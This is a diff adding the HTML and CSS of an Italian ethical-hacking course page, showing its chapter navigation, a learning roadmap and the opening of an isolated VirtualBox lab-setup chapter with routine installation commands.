@@ -1,0 +1,3216 @@
+<!DOCTYPE html>
+<html lang="it">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>White Hat Hacker — Guida Completa</title>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@400;500;700&family=IBM+Plex+Sans:wght@300;400;500;600&family=IBM+Plex+Serif:ital,wght@0,400;1,300&display=swap" rel="stylesheet">
+<style>
+:root {
+  --bg: #0d0f0e;
+  --bg2: #131614;
+  --bg3: #1a1d1b;
+  --bg4: #212522;
+  --border: #2a2e2b;
+  --border2: #353a36;
+  --text: #d4d9d5;
+  --text2: #8a9189;
+  --text3: #5a605b;
+  --green: #4ade80;
+  --green2: #22c55e;
+  --green3: #16a34a;
+  --greenDim: #1a3d28;
+  --greenDim2: #0f2219;
+  --red: #f87171;
+  --amber: #fbbf24;
+  --blue: #60a5fa;
+  --purple: #a78bfa;
+  --cyan: #22d3ee;
+  --accent: #4ade80;
+  --sidebar-w: 280px;
+  --header-h: 56px;
+}
+
+* { box-sizing: border-box; margin: 0; padding: 0; }
+
+html { font-size: 15px; }
+
+body {
+  background: var(--bg);
+  color: var(--text);
+  font-family: 'IBM Plex Sans', sans-serif;
+  line-height: 1.7;
+  display: flex;
+  flex-direction: column;
+  min-height: 100vh;
+}
+
+/* HEADER */
+header {
+  position: fixed;
+  top: 0; left: 0; right: 0;
+  height: var(--header-h);
+  background: var(--bg2);
+  border-bottom: 1px solid var(--border);
+  display: flex;
+  align-items: center;
+  padding: 0 20px;
+  gap: 16px;
+  z-index: 100;
+}
+
+.logo {
+  display: flex;
+  align-items: center;
+  gap: 10px;
+  text-decoration: none;
+}
+
+.logo-icon {
+  width: 30px; height: 30px;
+  background: var(--greenDim);
+  border: 1px solid var(--green3);
+  border-radius: 6px;
+  display: flex; align-items: center; justify-content: center;
+  font-family: 'JetBrains Mono', monospace;
+  font-size: 13px;
+  color: var(--green);
+  font-weight: 700;
+}
+
+.logo-text {
+  font-size: 14px;
+  font-weight: 600;
+  color: var(--text);
+  letter-spacing: -0.02em;
+}
+
+.logo-sub {
+  font-size: 11px;
+  color: var(--text3);
+  font-family: 'JetBrains Mono', monospace;
+}
+
+.header-right {
+  margin-left: auto;
+  display: flex;
+  align-items: center;
+  gap: 12px;
+}
+
+.progress-bar-wrap {
+  display: flex;
+  align-items: center;
+  gap: 8px;
+  font-size: 11px;
+  font-family: 'JetBrains Mono', monospace;
+  color: var(--text3);
+}
+
+.progress-bar {
+  width: 120px;
+  height: 3px;
+  background: var(--bg4);
+  border-radius: 2px;
+  overflow: hidden;
+}
+
+.progress-fill {
+  height: 100%;
+  background: var(--green);
+  border-radius: 2px;
+  transition: width 0.3s ease;
+  width: 0%;
+}
+
+.search-box {
+  display: flex;
+  align-items: center;
+  gap: 8px;
+  background: var(--bg3);
+  border: 1px solid var(--border);
+  border-radius: 6px;
+  padding: 6px 12px;
+  font-size: 12px;
+  color: var(--text3);
+  font-family: 'JetBrains Mono', monospace;
+  cursor: pointer;
+  transition: border-color 0.2s;
+}
+.search-box:hover { border-color: var(--border2); }
+
+/* LAYOUT */
+.layout {
+  display: flex;
+  margin-top: var(--header-h);
+  min-height: calc(100vh - var(--header-h));
+}
+
+/* SIDEBAR */
+.sidebar {
+  width: var(--sidebar-w);
+  flex-shrink: 0;
+  background: var(--bg2);
+  border-right: 1px solid var(--border);
+  position: fixed;
+  top: var(--header-h);
+  bottom: 0;
+  left: 0;
+  overflow-y: auto;
+  padding: 16px 0;
+}
+
+.sidebar::-webkit-scrollbar { width: 4px; }
+.sidebar::-webkit-scrollbar-track { background: transparent; }
+.sidebar::-webkit-scrollbar-thumb { background: var(--border2); border-radius: 2px; }
+
+.sidebar-section {
+  padding: 0 12px;
+  margin-bottom: 4px;
+}
+
+.sidebar-section-title {
+  font-size: 10px;
+  font-family: 'JetBrains Mono', monospace;
+  color: var(--text3);
+  letter-spacing: 0.1em;
+  text-transform: uppercase;
+  padding: 12px 8px 6px;
+}
+
+.nav-item {
+  display: flex;
+  align-items: center;
+  gap: 8px;
+  padding: 7px 8px;
+  border-radius: 6px;
+  cursor: pointer;
+  font-size: 13px;
+  color: var(--text2);
+  transition: all 0.15s;
+  line-height: 1.3;
+}
+
+.nav-item:hover {
+  background: var(--bg3);
+  color: var(--text);
+}
+
+.nav-item.active {
+  background: var(--greenDim2);
+  color: var(--green);
+  border: 1px solid var(--greenDim);
+}
+
+.nav-item .nav-num {
+  font-family: 'JetBrains Mono', monospace;
+  font-size: 10px;
+  color: var(--text3);
+  min-width: 20px;
+}
+
+.nav-item.active .nav-num { color: var(--green3); }
+
+.nav-sub {
+  padding-left: 16px;
+}
+
+.nav-sub .nav-item {
+  font-size: 12px;
+  padding: 5px 8px;
+}
+
+/* MAIN CONTENT */
+.main {
+  margin-left: var(--sidebar-w);
+  flex: 1;
+  max-width: 860px;
+  padding: 48px 56px 80px;
+}
+
+/* PAGE */
+.page { display: none; }
+.page.active { display: block; }
+
+/* TYPOGRAPHY */
+h1 {
+  font-family: 'IBM Plex Sans', sans-serif;
+  font-size: 2rem;
+  font-weight: 600;
+  color: #e8ede9;
+  letter-spacing: -0.03em;
+  line-height: 1.2;
+  margin-bottom: 8px;
+}
+
+.page-meta {
+  display: flex;
+  align-items: center;
+  gap: 12px;
+  margin-bottom: 32px;
+  padding-bottom: 24px;
+  border-bottom: 1px solid var(--border);
+}
+
+.tag {
+  font-family: 'JetBrains Mono', monospace;
+  font-size: 10px;
+  padding: 3px 8px;
+  border-radius: 4px;
+  letter-spacing: 0.05em;
+  text-transform: uppercase;
+}
+
+.tag-phase { background: var(--greenDim2); color: var(--green); border: 1px solid var(--greenDim); }
+.tag-time { background: var(--bg3); color: var(--text2); border: 1px solid var(--border); }
+.tag-level { background: #1a1a2e; color: var(--purple); border: 1px solid #2d2d4e; }
+
+h2 {
+  font-size: 1.2rem;
+  font-weight: 600;
+  color: #c8cfc9;
+  margin: 40px 0 12px;
+  padding-top: 40px;
+  border-top: 1px solid var(--border);
+  letter-spacing: -0.02em;
+}
+
+h2:first-of-type { border-top: none; padding-top: 0; margin-top: 0; }
+
+h3 {
+  font-size: 1rem;
+  font-weight: 600;
+  color: #b0b8b1;
+  margin: 24px 0 8px;
+  letter-spacing: -0.01em;
+}
+
+p { margin-bottom: 16px; color: var(--text); font-size: 0.95rem; }
+
+a { color: var(--green2); text-decoration: none; }
+a:hover { text-decoration: underline; }
+
+/* CALLOUT BOXES */
+.callout {
+  border-radius: 8px;
+  padding: 14px 16px;
+  margin: 20px 0;
+  display: flex;
+  gap: 12px;
+  font-size: 0.88rem;
+  line-height: 1.6;
+}
+
+.callout-icon {
+  font-size: 16px;
+  flex-shrink: 0;
+  margin-top: 1px;
+}
+
+.callout-content strong {
+  display: block;
+  font-size: 0.8rem;
+  font-weight: 600;
+  letter-spacing: 0.05em;
+  text-transform: uppercase;
+  margin-bottom: 4px;
+}
+
+.callout.info { background: #0d1b2e; border: 1px solid #1a3a5c; color: #7ab8f5; }
+.callout.info .callout-content strong { color: var(--blue); }
+.callout.warn { background: #1e1500; border: 1px solid #3d2e00; color: #d4a843; }
+.callout.warn .callout-content strong { color: var(--amber); }
+.callout.danger { background: #1e0d0d; border: 1px solid #3d1a1a; color: #e07878; }
+.callout.danger .callout-content strong { color: var(--red); }
+.callout.tip { background: var(--greenDim2); border: 1px solid var(--greenDim); color: #7dc99a; }
+.callout.tip .callout-content strong { color: var(--green); }
+
+/* CODE */
+pre {
+  background: #0a0c0b;
+  border: 1px solid var(--border);
+  border-radius: 8px;
+  padding: 16px 20px;
+  overflow-x: auto;
+  margin: 16px 0;
+  position: relative;
+}
+
+pre::-webkit-scrollbar { height: 4px; }
+pre::-webkit-scrollbar-track { background: transparent; }
+pre::-webkit-scrollbar-thumb { background: var(--border2); border-radius: 2px; }
+
+.code-header {
+  display: flex;
+  align-items: center;
+  justify-content: space-between;
+  background: #0a0c0b;
+  border: 1px solid var(--border);
+  border-bottom: none;
+  border-radius: 8px 8px 0 0;
+  padding: 8px 16px;
+  font-family: 'JetBrains Mono', monospace;
+  font-size: 11px;
+  color: var(--text3);
+}
+
+.code-header + pre {
+  border-radius: 0 0 8px 8px;
+  margin-top: 0;
+}
+
+.copy-btn {
+  background: var(--bg3);
+  border: 1px solid var(--border);
+  color: var(--text3);
+  font-family: 'JetBrains Mono', monospace;
+  font-size: 10px;
+  padding: 3px 8px;
+  border-radius: 4px;
+  cursor: pointer;
+  transition: all 0.15s;
+}
+.copy-btn:hover { border-color: var(--border2); color: var(--text2); }
+.copy-btn.copied { border-color: var(--green3); color: var(--green); }
+
+code {
+  font-family: 'JetBrains Mono', monospace;
+  font-size: 0.85rem;
+  line-height: 1.7;
+  color: #a8d4b0;
+}
+
+pre code { color: #c8d8ca; }
+
+/* Syntax highlighting */
+.kw { color: #82cfaa; font-weight: 500; }
+.cm { color: #4a5e4c; font-style: italic; }
+.st { color: #d4a843; }
+.nm { color: #7eb8d4; }
+.op { color: #7a8e7b; }
+.fl { color: #b39ddb; }
+
+/* Inline code */
+:not(pre) > code {
+  background: var(--bg3);
+  border: 1px solid var(--border);
+  padding: 1px 6px;
+  border-radius: 4px;
+  font-size: 0.82rem;
+  color: var(--green2);
+}
+
+/* TABLES */
+table {
+  width: 100%;
+  border-collapse: collapse;
+  margin: 20px 0;
+  font-size: 0.88rem;
+}
+
+th {
+  text-align: left;
+  padding: 10px 14px;
+  background: var(--bg3);
+  border: 1px solid var(--border);
+  font-family: 'JetBrains Mono', monospace;
+  font-size: 10px;
+  color: var(--text2);
+  letter-spacing: 0.05em;
+  text-transform: uppercase;
+  font-weight: 500;
+}
+
+td {
+  padding: 9px 14px;
+  border: 1px solid var(--border);
+  color: var(--text2);
+  vertical-align: top;
+}
+
+tr:hover td { background: var(--bg3); }
+
+td code { font-size: 0.8rem; }
+
+/* LISTS */
+ul, ol {
+  padding-left: 20px;
+  margin-bottom: 16px;
+}
+
+li {
+  color: var(--text2);
+  font-size: 0.93rem;
+  margin-bottom: 6px;
+  line-height: 1.6;
+}
+
+li strong { color: var(--text); font-weight: 500; }
+
+/* TOOL CARDS */
+.tool-grid {
+  display: grid;
+  grid-template-columns: repeat(auto-fill, minmax(200px, 1fr));
+  gap: 12px;
+  margin: 20px 0;
+}
+
+.tool-card {
+  background: var(--bg3);
+  border: 1px solid var(--border);
+  border-radius: 8px;
+  padding: 14px;
+  transition: border-color 0.2s;
+}
+
+.tool-card:hover { border-color: var(--border2); }
+
+.tool-name {
+  font-family: 'JetBrains Mono', monospace;
+  font-size: 12px;
+  font-weight: 700;
+  color: var(--green);
+  margin-bottom: 4px;
+}
+
+.tool-desc {
+  font-size: 11px;
+  color: var(--text3);
+  line-height: 1.5;
+}
+
+.tool-tag {
+  display: inline-block;
+  margin-top: 8px;
+  font-family: 'JetBrains Mono', monospace;
+  font-size: 9px;
+  padding: 2px 6px;
+  border-radius: 3px;
+  background: var(--bg4);
+  color: var(--text3);
+  border: 1px solid var(--border);
+}
+
+/* STEP BOXES */
+.steps {
+  counter-reset: step;
+  margin: 20px 0;
+}
+
+.step {
+  display: flex;
+  gap: 16px;
+  margin-bottom: 20px;
+  padding-bottom: 20px;
+  border-bottom: 1px solid var(--border);
+}
+
+.step:last-child { border-bottom: none; margin-bottom: 0; }
+
+.step-num {
+  counter-increment: step;
+  width: 28px;
+  height: 28px;
+  border-radius: 50%;
+  background: var(--greenDim2);
+  border: 1px solid var(--greenDim);
+  display: flex;
+  align-items: center;
+  justify-content: center;
+  font-family: 'JetBrains Mono', monospace;
+  font-size: 11px;
+  color: var(--green);
+  flex-shrink: 0;
+  margin-top: 2px;
+}
+
+.step-content h4 {
+  font-size: 0.93rem;
+  font-weight: 600;
+  color: var(--text);
+  margin-bottom: 6px;
+}
+
+.step-content p {
+  font-size: 0.88rem;
+  color: var(--text2);
+  margin-bottom: 0;
+}
+
+/* CHECKLIST */
+.checklist {
+  list-style: none;
+  padding: 0;
+  margin: 16px 0;
+}
+
+.checklist li {
+  display: flex;
+  align-items: flex-start;
+  gap: 10px;
+  padding: 8px 12px;
+  border-radius: 6px;
+  margin-bottom: 4px;
+  font-size: 0.9rem;
+  color: var(--text2);
+  cursor: pointer;
+  transition: background 0.15s;
+}
+
+.checklist li:hover { background: var(--bg3); }
+
+.checklist li.checked {
+  color: var(--text3);
+  text-decoration: line-through;
+}
+
+.check-box {
+  width: 16px;
+  height: 16px;
+  border: 1px solid var(--border2);
+  border-radius: 3px;
+  flex-shrink: 0;
+  margin-top: 2px;
+  display: flex;
+  align-items: center;
+  justify-content: center;
+  transition: all 0.15s;
+}
+
+.checklist li.checked .check-box {
+  background: var(--green3);
+  border-color: var(--green3);
+}
+
+.check-box svg { display: none; }
+.checklist li.checked .check-box svg { display: block; }
+
+/* OSI LAYER VIZ */
+.osi-layers {
+  margin: 20px 0;
+  border-radius: 8px;
+  overflow: hidden;
+  border: 1px solid var(--border);
+}
+
+.osi-layer {
+  display: grid;
+  grid-template-columns: 32px 80px 1fr 1fr;
+  align-items: center;
+  gap: 0;
+  border-bottom: 1px solid var(--border);
+  transition: background 0.15s;
+  cursor: default;
+}
+
+.osi-layer:last-child { border-bottom: none; }
+.osi-layer:hover { background: var(--bg3); }
+
+.osi-num {
+  background: var(--bg4);
+  height: 100%;
+  display: flex;
+  align-items: center;
+  justify-content: center;
+  font-family: 'JetBrains Mono', monospace;
+  font-size: 11px;
+  color: var(--text3);
+  padding: 10px;
+  border-right: 1px solid var(--border);
+}
+
+.osi-name {
+  padding: 10px 14px;
+  font-family: 'JetBrains Mono', monospace;
+  font-size: 11px;
+  font-weight: 500;
+  border-right: 1px solid var(--border);
+}
+
+.osi-data { padding: 10px 14px; font-size: 12px; color: var(--text2); border-right: 1px solid var(--border); }
+.osi-attack { padding: 10px 14px; font-size: 11px; }
+
+/* NAV BUTTONS */
+.page-nav {
+  display: flex;
+  justify-content: space-between;
+  margin-top: 56px;
+  padding-top: 24px;
+  border-top: 1px solid var(--border);
+}
+
+.page-nav-btn {
+  display: flex;
+  flex-direction: column;
+  gap: 4px;
+  padding: 12px 16px;
+  background: var(--bg3);
+  border: 1px solid var(--border);
+  border-radius: 8px;
+  cursor: pointer;
+  transition: all 0.15s;
+  text-align: left;
+  max-width: 220px;
+}
+
+.page-nav-btn:hover { border-color: var(--border2); background: var(--bg4); }
+.page-nav-btn.right { text-align: right; margin-left: auto; }
+
+.nav-btn-label {
+  font-size: 10px;
+  font-family: 'JetBrains Mono', monospace;
+  color: var(--text3);
+  text-transform: uppercase;
+  letter-spacing: 0.05em;
+}
+
+.nav-btn-title {
+  font-size: 13px;
+  font-weight: 500;
+  color: var(--text);
+}
+
+/* RESPONSIVE */
+@media (max-width: 768px) {
+  .sidebar { display: none; }
+  .main { margin-left: 0; padding: 24px 20px 60px; }
+}
+
+/* WELCOME PAGE */
+.welcome-hero {
+  padding: 32px 0 40px;
+  border-bottom: 1px solid var(--border);
+  margin-bottom: 40px;
+}
+
+.welcome-hero h1 {
+  font-size: 2.4rem;
+  margin-bottom: 16px;
+}
+
+.welcome-hero .subtitle {
+  font-size: 1rem;
+  color: var(--text2);
+  max-width: 560px;
+  line-height: 1.7;
+  font-family: 'IBM Plex Serif', serif;
+  font-style: italic;
+}
+
+.roadmap-grid {
+  display: grid;
+  grid-template-columns: repeat(3, 1fr);
+  gap: 12px;
+  margin: 28px 0;
+}
+
+.roadmap-card {
+  background: var(--bg3);
+  border: 1px solid var(--border);
+  border-radius: 10px;
+  padding: 16px;
+  cursor: pointer;
+  transition: all 0.2s;
+}
+
+.roadmap-card:hover {
+  border-color: var(--green3);
+  background: var(--greenDim2);
+}
+
+.rc-phase {
+  font-family: 'JetBrains Mono', monospace;
+  font-size: 10px;
+  color: var(--text3);
+  margin-bottom: 6px;
+}
+
+.rc-title {
+  font-size: 13px;
+  font-weight: 600;
+  color: var(--text);
+  margin-bottom: 4px;
+}
+
+.rc-time {
+  font-family: 'JetBrains Mono', monospace;
+  font-size: 10px;
+  color: var(--green3);
+}
+
+.terminal-intro {
+  background: #0a0c0b;
+  border: 1px solid var(--border);
+  border-radius: 8px;
+  padding: 20px;
+  font-family: 'JetBrains Mono', monospace;
+  font-size: 12px;
+  line-height: 2;
+  margin: 28px 0;
+}
+
+.t-prompt { color: var(--green); }
+.t-cmd { color: #a8d4b0; }
+.t-out { color: var(--text3); }
+.t-cursor {
+  display: inline-block;
+  width: 8px; height: 14px;
+  background: var(--green);
+  animation: blink 1s step-end infinite;
+  vertical-align: text-bottom;
+  margin-left: 2px;
+}
+@keyframes blink { 50% { opacity: 0; } }
+
+/* Divider */
+.divider {
+  border: none;
+  border-top: 1px solid var(--border);
+  margin: 28px 0;
+}
+
+/* Badge row */
+.badge-row {
+  display: flex;
+  flex-wrap: wrap;
+  gap: 8px;
+  margin: 12px 0;
+}
+
+.badge {
+  font-family: 'JetBrains Mono', monospace;
+  font-size: 10px;
+  padding: 4px 10px;
+  border-radius: 4px;
+  border: 1px solid;
+}
+
+.badge-green { background: var(--greenDim2); color: var(--green); border-color: var(--greenDim); }
+.badge-blue { background: #0d1b2e; color: var(--blue); border-color: #1a3a5c; }
+.badge-amber { background: #1e1500; color: var(--amber); border-color: #3d2e00; }
+.badge-red { background: #1e0d0d; color: var(--red); border-color: #3d1a1a; }
+.badge-purple { background: #1a1a2e; color: var(--purple); border-color: #2d2d4e; }
+.badge-cyan { background: #0d1e20; color: var(--cyan); border-color: #1a3e42; }
+</style>
+</head>
+<body>
+
+<header>
+  <div class="logo" onclick="showPage('home')" style="cursor:pointer">
+    <div class="logo-icon">WH</div>
+    <div>
+      <div class="logo-text">White Hat Hacker</div>
+      <div class="logo-sub">Guida Completa</div>
+    </div>
+  </div>
+  <div class="header-right">
+    <div class="progress-bar-wrap">
+      <span id="progress-label">0%</span>
+      <div class="progress-bar"><div class="progress-fill" id="progress-fill"></div></div>
+    </div>
+    <div class="search-box" onclick="focusSearch()">
+      <svg width="12" height="12" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><circle cx="11" cy="11" r="8"/><path d="m21 21-4.35-4.35"/></svg>
+      <span>Cerca...</span>
+      <span style="opacity:0.4">⌘K</span>
+    </div>
+  </div>
+</header>
+
+<div class="layout">
+
+<!-- SIDEBAR -->
+<nav class="sidebar">
+  <div class="sidebar-section">
+    <div class="sidebar-section-title">Introduzione</div>
+    <div class="nav-item active" onclick="showPage('home')" id="nav-home">
+      <span class="nav-num">00</span> Overview & Roadmap
+    </div>
+    <div class="nav-item" onclick="showPage('setup')" id="nav-setup">
+      <span class="nav-num">01</span> Setup del laboratorio
+    </div>
+    <div class="nav-item" onclick="showPage('legal')" id="nav-legal">
+      <span class="nav-num">02</span> Etica e aspetti legali
+    </div>
+  </div>
+
+  <div class="sidebar-section">
+    <div class="sidebar-section-title">Fase 0 — Fondamenta</div>
+    <div class="nav-item" onclick="showPage('osi')" id="nav-osi">
+      <span class="nav-num">03</span> Modello OSI & TCP/IP
+    </div>
+    <div class="nav-item" onclick="showPage('protocols')" id="nav-protocols">
+      <span class="nav-num">04</span> Protocolli fondamentali
+    </div>
+    <div class="nav-item" onclick="showPage('subnetting')" id="nav-subnetting">
+      <span class="nav-num">05</span> Subnetting & routing
+    </div>
+    <div class="nav-item" onclick="showPage('firewalls')" id="nav-firewalls">
+      <span class="nav-num">06</span> Firewall, proxy & IDS
+    </div>
+    <div class="nav-item" onclick="showPage('wireshark')" id="nav-wireshark">
+      <span class="nav-num">07</span> Wireshark & tcpdump
+    </div>
+    <div class="nav-item" onclick="showPage('linux')" id="nav-linux">
+      <span class="nav-num">08</span> Linux offensivo
+    </div>
+    <div class="nav-item" onclick="showPage('python')" id="nav-python">
+      <span class="nav-num">09</span> Python per il pentester
+    </div>
+  </div>
+
+  <div class="sidebar-section">
+    <div class="sidebar-section-title">Fase 1 — Ricognizione</div>
+    <div class="nav-item" onclick="showPage('osint')" id="nav-osint">
+      <span class="nav-num">10</span> OSINT passivo
+    </div>
+    <div class="nav-item" onclick="showPage('dns-enum')" id="nav-dns-enum">
+      <span class="nav-num">11</span> DNS & subdomain enum
+    </div>
+    <div class="nav-item" onclick="showPage('footprinting')" id="nav-footprinting">
+      <span class="nav-num">12</span> Footprinting attivo
+    </div>
+  </div>
+
+  <div class="sidebar-section">
+    <div class="sidebar-section-title">Fase 2 — Scanning</div>
+    <div class="nav-item" onclick="showPage('nmap')" id="nav-nmap">
+      <span class="nav-num">13</span> Nmap in profondità
+    </div>
+    <div class="nav-item" onclick="showPage('enum-services')" id="nav-enum-services">
+      <span class="nav-num">14</span> Enumeration dei servizi
+    </div>
+    <div class="nav-item" onclick="showPage('burp')" id="nav-burp">
+      <span class="nav-num">15</span> Burp Suite
+    </div>
+    <div class="nav-item" onclick="showPage('web-scanning')" id="nav-web-scanning">
+      <span class="nav-num">16</span> Web scanning
+    </div>
+  </div>
+
+  <div class="sidebar-section">
+    <div class="sidebar-section-title">Fase 3 — Exploitation</div>
+    <div class="nav-item" onclick="showPage('owasp')" id="nav-owasp">
+      <span class="nav-num">17</span> OWASP Top 10
+    </div>
+    <div class="nav-item" onclick="showPage('sqli')" id="nav-sqli">
+      <span class="nav-num">18</span> SQL Injection
+    </div>
+    <div class="nav-item" onclick="showPage('xss')" id="nav-xss">
+      <span class="nav-num">19</span> XSS & Client-side
+    </div>
+    <div class="nav-item" onclick="showPage('web-vulns')" id="nav-web-vulns">
+      <span class="nav-num">20</span> SSRF, XXE, IDOR, upload
+    </div>
+    <div class="nav-item" onclick="showPage('metasploit')" id="nav-metasploit">
+      <span class="nav-num">21</span> Metasploit Framework
+    </div>
+    <div class="nav-item" onclick="showPage('passwords')" id="nav-passwords">
+      <span class="nav-num">22</span> Password attacks
+    </div>
+    <div class="nav-item" onclick="showPage('mitm')" id="nav-mitm">
+      <span class="nav-num">23</span> MITM & ARP spoofing
+    </div>
+    <div class="nav-item" onclick="showPage('active-directory')" id="nav-active-directory">
+      <span class="nav-num">24</span> Active Directory
+    </div>
+  </div>
+
+  <div class="sidebar-section">
+    <div class="sidebar-section-title">Fase 4 — Post-exploitation</div>
+    <div class="nav-item" onclick="showPage('privesc')" id="nav-privesc">
+      <span class="nav-num">25</span> Privilege escalation
+    </div>
+    <div class="nav-item" onclick="showPage('persistence')" id="nav-persistence">
+      <span class="nav-num">26</span> Persistence
+    </div>
+    <div class="nav-item" onclick="showPage('pivoting')" id="nav-pivoting">
+      <span class="nav-num">27</span> Pivoting & tunneling
+    </div>
+    <div class="nav-item" onclick="showPage('evasion')" id="nav-evasion">
+      <span class="nav-num">28</span> AV/EDR evasion
+    </div>
+    <div class="nav-item" onclick="showPage('reporting')" id="nav-reporting">
+      <span class="nav-num">29</span> Report writing
+    </div>
+  </div>
+
+  <div class="sidebar-section">
+    <div class="sidebar-section-title">Certificazioni & Risorse</div>
+    <div class="nav-item" onclick="showPage('certs')" id="nav-certs">
+      <span class="nav-num">30</span> Percorso certificazioni
+    </div>
+    <div class="nav-item" onclick="showPage('labs')" id="nav-labs">
+      <span class="nav-num">31</span> Lab & piattaforme
+    </div>
+    <div class="nav-item" onclick="showPage('resources')" id="nav-resources">
+      <span class="nav-num">32</span> Libri & risorse
+    </div>
+  </div>
+</nav>
+
+<!-- MAIN CONTENT -->
+<main class="main">
+
+<!-- HOME PAGE -->
+<div class="page active" id="page-home">
+  <div class="welcome-hero">
+    <h1>White Hat Hacker<br><span style="color:var(--green)">Guida Completa</span></h1>
+    <p class="subtitle">Da zero al penetration tester professionista. Ogni concetto spiegato dall'interno, ogni strumento padroneggiato, ogni vulnerabilità compresa.</p>
+  </div>
+
+  <div class="terminal-intro">
+    <div><span class="t-prompt">root@kali:~$</span> <span class="t-cmd">whoami</span></div>
+    <div><span class="t-out"># Futuro white hat hacker. Basi di informatica presenti.</span></div>
+    <div><span class="t-prompt">root@kali:~$</span> <span class="t-cmd">cat /etc/motd</span></div>
+    <div><span class="t-out"># "Understanding is the weapon. Tools are just the trigger."</span></div>
+    <div><span class="t-prompt">root@kali:~$</span> <span class="t-cursor"></span></div>
+  </div>
+
+  <h2>Percorso di apprendimento</h2>
+  <p>Questa guida segue il ciclo reale di un penetration test, dal setup del laboratorio alla consegna del report. Ogni fase costruisce sulla precedente.</p>
+
+  <div class="roadmap-grid">
+    <div class="roadmap-card" onclick="showPage('setup')">
+      <div class="rc-phase">FASE 0A</div>
+      <div class="rc-title">Setup Lab</div>
+      <div class="rc-time">1–2 settimane</div>
+    </div>
+    <div class="roadmap-card" onclick="showPage('osi')">
+      <div class="rc-phase">FASE 0B</div>
+      <div class="rc-title">Reti & OS</div>
+      <div class="rc-time">4–6 settimane</div>
+    </div>
+    <div class="roadmap-card" onclick="showPage('python')">
+      <div class="rc-phase">FASE 0C</div>
+      <div class="rc-title">Programmazione</div>
+      <div class="rc-time">4–6 settimane</div>
+    </div>
+    <div class="roadmap-card" onclick="showPage('osint')">
+      <div class="rc-phase">FASE 1</div>
+      <div class="rc-title">Ricognizione</div>
+      <div class="rc-time">1–2 mesi</div>
+    </div>
+    <div class="roadmap-card" onclick="showPage('nmap')">
+      <div class="rc-phase">FASE 2</div>
+      <div class="rc-title">Scanning & Enum</div>
+      <div class="rc-time">2–3 mesi</div>
+    </div>
+    <div class="roadmap-card" onclick="showPage('owasp')">
+      <div class="rc-phase">FASE 3</div>
+      <div class="rc-title">Exploitation</div>
+      <div class="rc-time">3–5 mesi</div>
+    </div>
+    <div class="roadmap-card" onclick="showPage('privesc')">
+      <div class="rc-phase">FASE 4</div>
+      <div class="rc-title">Post-exploitation</div>
+      <div class="rc-time">2–3 mesi</div>
+    </div>
+    <div class="roadmap-card" onclick="showPage('certs')">
+      <div class="rc-phase">FASE 5</div>
+      <div class="rc-title">Certificazioni</div>
+      <div class="rc-time">continuo</div>
+    </div>
+    <div class="roadmap-card" onclick="showPage('labs')">
+      <div class="rc-phase">SEMPRE</div>
+      <div class="rc-title">Lab & pratica</div>
+      <div class="rc-time">ogni giorno</div>
+    </div>
+  </div>
+
+  <h2>Il tuo setup</h2>
+  <div class="callout tip">
+    <div class="callout-icon">💻</div>
+    <div class="callout-content">
+      <strong>Configurazione ideale</strong>
+      Hai già quello che serve: <strong>macOS</strong> per il lavoro quotidiano e la documentazione, <strong>Ubuntu</strong> come macchina offensiva principale su cui installare Kali o configurare l'ambiente di attacco.
+    </div>
+  </div>
+
+  <h2>Come usare questa guida</h2>
+  <ul>
+    <li><strong>Segui l'ordine.</strong> Ogni capitolo presuppone i precedenti.</li>
+    <li><strong>Applica subito.</strong> Ogni sezione ha esercizi pratici nel tuo lab.</li>
+    <li><strong>Usa le checklist.</strong> Trovi checkbox interattive per tracciare i tuoi progressi.</li>
+    <li><strong>Non copiare i comandi.</strong> Capiscili. Modificali. Rompili.</li>
+  </ul>
+</div>
+
+<!-- SETUP LAB -->
+<div class="page" id="page-setup">
+  <h1>Setup del laboratorio</h1>
+  <div class="page-meta">
+    <span class="tag tag-phase">Fase 0</span>
+    <span class="tag tag-time">1–2 settimane</span>
+    <span class="tag tag-level">Fondamentale</span>
+  </div>
+
+  <p>Prima di toccare un singolo strumento offensivo, devi avere un ambiente isolato e controllato. Fare pentesting sulla rete di casa senza isolamento è pericoloso e potenzialmente illegale anche verso te stesso.</p>
+
+  <div class="callout danger">
+    <div class="callout-icon">⚠️</div>
+    <div class="callout-content">
+      <strong>Isolamento obbligatorio</strong>
+      Tutto il traffico di attacco deve restare all'interno delle VM in rete host-only o internal. Non usare mai strumenti offensivi sulla rete domestica reale senza permesso esplicito di tutti i dispositivi.
+    </div>
+  </div>
+
+  <h2>Architettura del lab</h2>
+  <p>Sul tuo Ubuntu fisso installi VirtualBox e crei due reti virtuali:</p>
+  <ul>
+    <li><strong>NAT Network</strong> — le VM accedono a internet attraverso il tuo host (per aggiornamenti)</li>
+    <li><strong>Internal Network / Host-Only</strong> — rete isolata solo per il traffico di attacco tra VM</li>
+  </ul>
+
+  <h2>Installazione VirtualBox su Ubuntu</h2>
+  <div class="code-header"><span>bash — Ubuntu</span><button class="copy-btn" onclick="copyCode(this)">copy</button></div>
+  <pre><code><span class="cm"># Aggiorna il sistema</span>
+sudo apt update && sudo apt upgrade -y
+
+<span class="cm"># Installa VirtualBox</span>
+sudo apt install virtualbox virtualbox-ext-pack -y
+
+<span class="cm"># Aggiungi il tuo utente al gruppo vboxusers</span>
+sudo usermod -aG vboxusers $USER
+
+<span class="cm"># Riavvia o ri-logga per applicare il gruppo</span>
+newgrp vboxusers</code></pre>
+
+  <h2>VM da creare</h2>
+  <table>
+    <tr><th>VM</th><th>Ruolo</th><th>RAM</th><th>Disco</th><th>Note</th></tr>
+    <tr><td><code>Kali Linux</code></td><td>Attaccante</td><td>4 GB</td><td>40 GB</td><td>Tutti i tool preinstallati</td></tr>
+    <tr><td><code>Metasploitable 2</code></td><td>Target Linux</td><td>512 MB</td><td>8 GB</td><td>Vulnerabile by design</td></tr>
+    <tr><td><code>Windows 10</code></td><td>Target Windows</td><td>4 GB</td><td>60 GB</td><td>Trial Microsoft, disabilita Defender</td></tr>
+    <tr><td><code>Windows Server 2019</code></td><td>Target AD</td><td>4 GB</td><td>60 GB</td><td>Per lab Active Directory</td></tr>
+    <tr><td><code>DVWA / WebGoat</code></td><td>Target web</td><td>1 GB</td><td>10 GB</td><td>Oppure Docker su Ubuntu</td></tr>
+  </table>
+
+  <h2>Configurazione rete VirtualBox</h2>
+  <div class="code-header"><span>bash — configurazione reti</span><button class="copy-btn" onclick="copyCode(this)">copy</button></div>
